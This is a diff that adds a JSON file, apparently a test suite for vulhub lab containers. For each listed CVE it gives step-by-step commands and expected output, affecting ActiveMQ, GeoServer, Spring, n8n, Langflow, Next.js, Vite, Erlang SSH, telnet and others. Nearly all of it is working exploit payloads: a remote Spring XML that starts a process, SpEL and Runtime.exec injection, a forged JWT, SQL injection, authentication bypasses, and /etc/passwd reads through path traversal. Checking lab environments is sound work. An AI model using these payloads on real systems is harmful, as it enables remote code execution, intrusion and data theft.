@@ -1,0 +1,524 @@
+{
+  "activemq": {
+    "CVE-2026-34197": {
+      "tasks": [
+        {
+          "id": "create malicious xml",
+          "command": "cat > poc.xml << 'EOF'\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<beans xmlns=\"http://www.springframework.org/schema/beans\"\n       xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\"\n       xsi:schemaLocation=\"http://www.springframework.org/schema/beans\n       http://www.springframework.org/schema/beans/spring-beans.xsd\">\n    <bean id=\"exec\" class=\"java.lang.ProcessBuilder\" init-method=\"start\">\n        <constructor-arg>\n            <list>\n                <value>bash</value>\n                <value>-c</value>\n                <value><![CDATA[id > /tmp/success]]></value>\n            </list>\n        </constructor-arg>\n    </bean>\n</beans>\nEOF"
+        },
+        {
+          "id": "start http server",
+          "command": "timeout 30 python3 -m http.server 8000 > http.log 2>&1 &"
+        },
+        {
+          "id": "wait http server",
+          "command": "sleep 20"
+        },
+        {
+          "id": "exploit activemq",
+          "command": "curl -X POST http://{ip}:8161/api/jolokia/ -H 'Content-Type: application/json' -u admin:admin -d '{\"type\":\"exec\",\"mbean\":\"org.apache.activemq:type=Broker,brokerName=localhost\",\"operation\":\"addNetworkConnector(java.lang.String)\",\"arguments\":[\"static:(vm://evil?brokerConfig=xbean:http://172.17.0.1:8000/poc.xml)\"]}}'",
+          "expect": "\"status\":200"
+        },
+        {
+          "id": "wait execution",
+          "command": "sleep 5"
+        },
+        {
+          "id": "verify command execution",
+          "command": "docker exec $(docker ps -q --filter ancestor='vulhub/activemq:6.2.2') cat /tmp/success",
+          "expect_any": [
+            "uid=",
+            "gid="
+          ]
+        }
+      ]
+    }
+  },
+  "apache-cxf": {
+    "CVE-2024-28752": {
+      "tasks": [
+        {
+          "id": "wait startup",
+          "command": "sleep 20"
+        },
+        {
+          "id": "exploit CXF server",
+          "command": "echo -ne '------kkkkkk123123213\\r\\nContent-Disposition: form-data; name=\"1\"\\r\\n\\r\\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:web=\"http://service.namespace/\"><soapenv:Header/><soapenv:Body><web:test><arg0><count><xop:Include xmlns:xop=\"http://www.w3.org/2004/08/xop/include\" href=\"file:///etc/hosts\"></xop:Include></count></arg0></web:test></soapenv:Body></soapenv:Envelope>\\r\\n------kkkkkk123123213--' | curl -X POST \"http://{ip}:8080/test\" -H \"Content-Type: multipart/related; boundary=----kkkkkk123123213\" --data-binary @-",
+          "expect": "Unmarshalling Error: Not a number"
+        }
+      ]
+    }
+  },
+  "comfyui": {
+    "CVE-2025-67303": {
+      "tasks": [
+        {
+          "id": "cleanup old git server",
+          "command": "pkill -f evil-git-server.py || true"
+        },
+        {
+          "id": "start evil git server",
+          "command": "python -u evil-git-server.py > server.log 2>&1 &"
+        },
+        {
+          "id": "wait for services",
+          "command": "sleep 20"
+        },
+        {
+          "id": "check old vuln",
+          "command": "IP=$(hostname -I | cut -d' ' -f1); curl -i -X POST 'http://{ip}:8188/customnode/install/git_url' -H 'Content-Type: text/plain' -d \"http://$IP:9999/evil-node\"",
+          "expect": "403"
+        },
+        {
+          "id": "backup original config",
+          "command": "curl -s 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini' > original_config.ini"
+        },
+        {
+          "id": "verify original config",
+          "command": "grep 'security_level' original_config.ini",
+          "expect": "security_level = normal"
+        },
+        {
+          "id": "modify config to weak",
+          "command": "sed 's/security_level = normal/security_level = weak/' original_config.ini > modified_config.ini"
+        },
+        {
+          "id": "upload modified config",
+          "command": "curl -i -X POST 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini' -H 'Content-Type: application/octet-stream' --data-binary @modified_config.ini",
+          "expect": "200 OK"
+        },
+        {
+          "id": "restart container",
+          "command": "docker restart $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.37-with-manager')"
+        },
+        {
+          "id": "wait after restart",
+          "command": "sleep 25"
+        },
+        {
+          "id": "verify weak config",
+          "command": "curl -s 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini'",
+          "expect": "security_level = weak"
+        },
+        {
+          "id": "send install request",
+          "command": "IP=$(hostname -I | cut -d' ' -f1); curl -i -X POST 'http://{ip}:8188/customnode/install/git_url' -H 'Content-Type: text/plain' -d \"http://$IP:9999/evil-node\""
+        },
+        {
+          "id": "wait for payload execution",
+          "command": "sleep 5"
+        },
+        {
+          "id": "check success",
+          "command": "docker exec $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.37-with-manager') ls -al /tmp/",
+          "expect": "success"
+        },
+        {
+          "id": "restore original config",
+          "command": "curl -i -X POST 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini' -H 'Content-Type: application/octet-stream' --data-binary @original_config.ini",
+          "expect": "200 OK"
+        },
+        {
+          "id": "restart after restore",
+          "command": "docker restart $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.37-with-manager')"
+        },
+        {
+          "id": "wait after restore restart",
+          "command": "sleep 20"
+        },
+        {
+          "id": "verify restored config",
+          "command": "curl -s 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini'",
+          "expect": "security_level = normal"
+        },
+        {
+          "id": "stop git server",
+          "command": "pkill -f evil-git-server.py || true"
+        }
+      ]
+    },
+    "CVE-2026-22777": {
+      "tasks": [
+        {
+          "id": "cleanup old git server",
+          "command": "pkill -f evil-git-server.py || true"
+        },
+        {
+          "id": "start evil git server",
+          "command": "python -u evil-git-server.py > server.log 2>&1 &"
+        },
+        {
+          "id": "wait for services",
+          "command": "sleep 20"
+        },
+        {
+          "id": "check old vuln",
+          "command": "curl -i 'http://{ip}:8188/userdata/ComfyUI-Manager%2Fconfig.ini'",
+          "expect": "404"
+        },
+        {
+          "id": "modify config to weak",
+          "command": "curl -i 'http://{ip}:8188/api/manager/db_mode?value=cache%0Dsecurity_level%20=%20weak'",
+          "expect": "200"
+        },
+        {
+          "id": "restart container",
+          "command": "docker restart $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.39.1-with-manager')"
+        },
+        {
+          "id": "wait after restart",
+          "command": "sleep 25"
+        },
+        {
+          "id": "send install request",
+          "command": "IP=$(hostname -I | cut -d' ' -f1); curl -i -X POST 'http://{ip}:8188/customnode/install/git_url' -H 'Content-Type: text/plain' -d \"http://$IP:9999/evil-node\""
+        },
+        {
+          "id": "wait for payload execution",
+          "command": "sleep 5"
+        },
+        {
+          "id": "check success",
+          "command": "docker exec $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.39.1-with-manager') ls -al /tmp/",
+          "expect": "success"
+        },
+        {
+          "id": "restore original config",
+          "command": "curl -i 'http://{ip}:8188/api/manager/db_mode?value=cache%0Dsecurity_level%20=%20normal'",
+          "expect": "200"
+        },
+        {
+          "id": "restart container",
+          "command": "docker restart $(docker ps -q --filter 'ancestor=vulhub/comfyui:3.39.1-with-manager')"
+        },
+        {
+          "id": "wait after restart",
+          "command": "sleep 20"
+        },
+        {
+          "id": "stop git server",
+          "command": "pkill -f evil-git-server.py || true"
+        }
+      ]
+    }
+  },
+  "dataease": {
+    "CVE-2025-49001": {
+      "tasks": [
+        {
+          "id": "wait startup",
+          "command": "sleep 200"
+        },
+        {
+          "id": "access user info without token",
+          "command": "curl http://{ip}:8100/de2api/user/info",
+          "expect": "401"
+        },
+        {
+          "id": "access user info with token",
+          "command": "curl -sS -D - -H \"X-DE-TOKEN: $(python3 -c \"import jwt,time; print(jwt.encode({{'uid':1,'oid':1,'exp':int(time.time())+3600}}, 'any-secret-will-do', algorithm='HS256'))\")\" http://{ip}:8100/de2api/user/info",
+          "expect": "400"
+        }
+      ]
+    }
+  },
+  "django": {
+    "CVE-2022-34265": {
+      "tasks": [
+        {
+          "id": "wait startup",
+          "command": "sleep 20"
+        },
+        {
+          "id": "check target up",
+          "command": "curl -I http://{ip}:8000"
+        },
+        {
+          "id": "detect DATE_TRUNC",
+          "command": "curl 'http://{ip}:8000/?date=xxxx%27xxxx%27'",
+          "expect": "SELECT DATE_TRUNC"
+        }
+      ]
+    }
+  },
+  "erlang": {
+    "CVE-2025-32433": {
+      "tasks": [
+        {
+          "id": "wait environment",
+          "command": "sleep 20"
+        },
+        {
+          "id": "send exploit to server",
+          "command": "python exploit.py -t 127.0.0.1 -p 2222 -c 'touch /tmp/success'",
+          "expect": "Received response"
+        },
+        {
+          "id": "verify command execution",
+          "command": "docker exec $(docker ps -qf 'ancestor=vulhub/erlang:27.3.2-with-ssh') ls -al /tmp/",
+          "expect": "success"
+        }
+      ]
+    }
+  },
+  "geoserver": {
+    "CVE-2023-25157": {
+      "tasks": [
+        {
+          "id": "wait startup",
+          "command": "sleep 40"
+        },
+        {
+          "id": "List of Feature Type",
+          "command": "curl 'http://{ip}:8080/geoserver/ows?service=WFS&version=1.0.0&request=GetCapabilities'",
+          "expect": "vulhub:example"
+        },
+        {
+          "id": "Get attributes from a feature type",
+          "command": "curl 'http://{ip}:8080/geoserver/ows?service=wfs&version=1.0.0&request=DescribeFeatureType&typeName=ne:populated_places'",
+          "expect": "name=\"name\""
+        },
+        {
+          "id": "Trigger an SQL injection",
+          "command": "curl 'http://{ip}:8080/geoserver/ows?service=wfs&version=1.0.0&request=GetFeature&typeName=vulhub:example&CQL_FILTER=strStartsWith%28name%2C%27x%27%27%29+%3D+true+and+1%3D%28SELECT+CAST+%28%28SELECT+version()%29+AS+integer%29%29+--+%27%29+%3D+true'",
+          "expect": "PostgreSQL"
+        }
+      ]
+    },
+    "CVE-2024-36401": {
+      "tasks": [
+        {
+          "id": "wait startup",
+          "command": "sleep 20"
+        },
+        {
+          "id": "GET POC",
+          "command": "curl \"http://{ip}:8080/geoserver/wfs?service=WFS&version=2.0.0&request=GetPropertyValue&typeNames=sf:archsites&valueReference=exec(java.lang.Runtime.getRuntime(),'touch%20/tmp/success1')\""
+        },
+        {
+          "id": "POST POC",
+          "command": "curl -X POST http://{ip}:8080/geoserver/wfs -H \"Content-Type: application/xml\" -d \"<wfs:GetPropertyValue service='WFS' version='2.0.0' xmlns:topp='http://www.openplans.org/topp' xmlns:fes='http://www.opengis.net/fes/2.0' xmlns:wfs='http://www.opengis.net/wfs/2.0'><wfs:Query typeNames='sf:archsites'/><wfs:valueReference>exec(java.lang.Runtime.getRuntime(),'touch /tmp/success2')</wfs:valueReference></wfs:GetPropertyValue>\""
+        },
+        {
+          "id": "Check the result",
+          "command": "docker exec $(docker ps -q --filter ancestor='vulhub/geoserver:2.23.2') ls -lh /tmp",
+          "expect_all": [
+            "success1",
+            "success2"
+          ]
+        }
+      ]
+    }
+  },
+  "inetutils": {
+    "CVE-2026-24061": {
+      "tasks": [
+        {
+          "id": "wait http server",
+          "command": "sleep 3"
+        },
+        {
+          "id": "send exploit to server",
+          "command": "USER=\"-f root\" telnet -a {ip} 2323"
+        },
+        {
+          "id": "verify command execution",
+          "command": "uname -a",
+          "expect": "Linux kali"
+        },
+        {
+          "id": "verify command execution",
+          "command": "cat /etc/passwd",
+          "expect": "root:"
+        }
+      ]
+    }
+  },
+  "ingress-nginx": {
+    "CVE-2025-1974": {
+      "tasks": [
+        {
+          "id": "wait http server",
+          "command": "sleep 3"
+        },
+        {
+          "id": "send exploit to server",
+          "command": "gcc -shared -fPIC -o shell.so shell.c"
+        },
+        {
+          "id": "verify command execution",
+          "command": "uname -a",
+          "expect": "Linux kali"
+        },
+        {
+          "id": "verify command execution",
+          "command": "cat /etc/passwd",
+          "expect": "root:"
+        }
+      ]
+    }
+  },
+  "langflow": {
+    "CVE-2025-3248": {
+      "tasks": [
+        {
+          "id": "wait http server",
+          "command": "sleep 30"
+        },
+        {
+          "id": "verify command execution",
+          "command": "curl -X POST 'http://{ip}:7860/api/v1/validate/code' -H 'Content-Type: application/json' -d '{\"code\": \"@exec(\"raise Exception(__import__(\\\\\"subprocess\\\\\").check_output([\\\\\"id\\\\\"]))\")\\ndef foo():\\n  pass\"}'",
+          "expect": "uid="
+        }
+      ]
+    }
+  },
+  "n8n": {
+    "CVE-2025-68613": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 15"
+        },
+        {
+          "id": "verify command execution",
+          "command": "python exploit.py http://{ip}:5678 /form/vulnerable-form --cmd id",
+          "expect_all": [
+            "HOME directory: /root",
+            "Admin user: admin@vulhub.org",
+            "Token forge: OK",
+            "Admin access: GRANTED!",
+            "Cookie: n8n-auth",
+            "uid="
+          ]
+        }
+      ]
+    },
+    "CVE-2026-21858": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 20"
+        },
+        {
+          "id": "verify submission form with file upload ",
+          "command": "curl http://{ip}:5678/form/vulnerable-form",
+          "expect": "class='form-label form-required' for='field-2'"
+        },
+        {
+          "id": "execute exploit",
+          "command": "curl -X POST 'http://{ip}:5678/form/vulnerable-form' -H 'Content-Type: application/json' -d '{\"data\":{{}},\"files\":{\"file1\":{\"filepath\":\"/etc/passwd\",\"originalFilename\":\"test.bin\",\"mimetype\":\"application/octet-stream\",\"size\":12345}}}}}}'",
+          "expect": "root:"
+        }
+      ]
+    }
+  },
+  "next.js": {
+    "CVE-2025-29927": {
+      "tasks": [
+        {
+          "id": "wait http server",
+          "command": "sleep 5"
+        },
+        {
+          "id": "check website unauthorized",
+          "command": "curl -i http://{ip}:3000",
+          "expect": "login"
+        },
+        {
+          "id": "exploit get unauthorized access",
+          "command": "curl -i -H 'x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware' http://{ip}:3000",
+          "expect_all": [
+            "200",
+            "Admin Dashboard"
+          ]
+        }
+      ]
+    }
+  },
+  "spring": {
+    "CVE-2022-22963": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 15"
+        },
+        {
+          "id": "Exploit",
+          "command": "curl -X POST \"http://{ip}:8080/functionRouter\" -H \"Host: localhost:8080\" -H \"Accept-Encoding: gzip, deflate\" -H \"Accept: */*\" -H \"Accept-Language: en\" -H \"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36\" -H \"Connection: close\" -H \"spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec('touch /tmp/success')\" -H \"Content-Type: text/plain\" -d \"test\""
+        },
+        {
+          "id": "verify",
+          "command": "docker exec $(docker ps -q --filter ancestor='vulhub/spring-cloud-function:3.2.2') ls -lh /tmp",
+          "expect": "success"
+        }
+      ]
+    },
+    "CVE-2025-41242": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 15"
+        },
+        {
+          "id": "Exploit",
+          "command": "python3 poc.py http://{ip}:8080 -f /etc/passwd",
+          "expect": "root:"
+        }
+      ]
+    }
+  },
+  "tomcat": {
+    "CVE-2025-24813": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 10"
+        },
+        {
+          "id": "check for vulnerbility",
+          "command": "python CVE_2025_24813.py -u {ip}:8080",
+          "expect": "Vulnerability exists in target"
+        }
+      ]
+    }
+  },
+  "vite": {
+    "CVE-2025-30208": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 5"
+        },
+        {
+          "id": "check for old tactic",
+          "command": "curl http://{ip}:5173/@fs/etc/passwd",
+          "expect": "403 Restricted"
+        },
+        {
+          "id": "exploit target",
+          "command": "curl http://{ip}:5173/@fs/etc/passwd?raw??",
+          "expect": "root:"
+        }
+      ]
+    },
+    "CVE-2025-32395": {
+      "tasks": [
+        {
+          "id": "wait enviroment to setup",
+          "command": "sleep 5"
+        },
+        {
+          "id": "check for old tactic",
+          "command": "curl http://{ip}:5173/@fs/etc/passwd",
+          "expect": "403 Restricted"
+        },
+        {
+          "id": "exploit target",
+          "command": "curl --request-target '/@fs/usr/src/#/../../../../../etc/passwd' http://{ip}:5173",
+          "expect": "root:"
+        }
+      ]
+    }
+  }
+}
